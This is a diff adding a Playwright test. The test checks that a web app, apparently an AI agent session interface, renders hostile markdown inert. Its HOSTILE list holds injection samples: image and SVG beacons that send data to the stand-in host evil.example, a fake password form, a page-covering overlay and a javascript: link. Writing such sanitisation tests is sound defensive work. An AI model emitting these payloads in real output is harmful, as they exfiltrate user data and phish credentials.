@@ -5876,3 +5876,54 @@ test('a budget per session is saved with the defaults', async ({ page }) => {
   await page.reload();
   await expect(budget).toHaveValue('');
 });
+
+// Everything an agent writes, and what a user pastes, is hostile: none of it may load a remote image, draw a
+// form or cover the page.
+const HOSTILE = [
+  '<b>raw</b> <img src="https://evil.example/?d=1"> <svg><image href="https://evil.example/?d=2"></image></svg>',
+  '![tracker](https://evil.example/?d=3)',
+  '<form action="https://evil.example/"><input type=password><button>Sign in</button></form>',
+  '<div style="position:fixed;inset:0">cover</div>',
+  '[run](javascript:alert(1)) - [ ] task',
+].join('\n\n');
+
+test('hostile markdown renders inert in messages, highlights and proposals', async ({ page }) => {
+  const remote: string[] = [];
+  page.on('request', (request) => {
+    if (new URL(request.url()).hostname === 'evil.example') remote.push(request.url());
+  });
+  await page.route('https://evil.example/**', (route) => route.abort());
+
+  const id = await createSession(page, `Look at sloppod\n\n${HOSTILE}`);
+  await expect(agentMessages(page).first()).toBeVisible();
+  await page.request.post(`/_mock/say?session=${id}&text=${encodeURIComponent(HOSTILE)}`);
+  await expect(agentMessages(page).filter({ hasText: 'Sign in' })).toBeVisible();
+  await finishTurn(page);
+  // A highlight, which the mock makes from a prompt.
+  const box = page.getByRole('textbox', { name: 'Prompt' });
+  await box.fill(`Highlight: ${HOSTILE}`);
+  await box.press('Enter');
+  await expect(page.getByTestId('highlight-card')).toBeVisible();
+  await expect(phase(page)).toHaveAttribute('data-phase', 'idle');
+  await expectInert(page);
+  // Raw HTML reads as it was written.
+  await expect(agentMessages(page).filter({ hasText: 'Sign in' }).locator('.markdown').first()).toContainText('<b>raw</b> <img src="https://evil.example/?d=1">');
+  await expect(page.getByTestId('highlight-card').locator('.markdown')).toContainText('<form action="https://evil.example/">');
+  // An image from another origin is a link showing its alt text.
+  await expect(page.getByTestId('highlight-card').getByRole('link', { name: 'tracker' })).toHaveAttribute('href', 'https://evil.example/?d=3');
+
+  // A proposal's body, in a session of its own.
+  await createSession(page, `File issues for sloppod with body:\n${HOSTILE}`);
+  await page.getByTestId('proposal-card').getByRole('button', { name: 'Review' }).click();
+  await expect(page.getByTestId('proposal-detail').locator('.markdown')).toContainText('<form action="https://evil.example/">');
+  await expectInert(page);
+  expect(remote).toEqual([]);
+});
+
+async function expectInert(page: Page) {
+  const markdown = page.locator('.markdown');
+  expect(await markdown.count()).toBeGreaterThanOrEqual(2);
+  for (const selector of ['form', 'input', 'button', 'svg', 'image', '[style]', '[class]', '[id]', 'img[src^="http"]', 'a[href^="javascript"]']) {
+    await expect(markdown.locator(selector), selector).toHaveCount(0);
+  }
+}
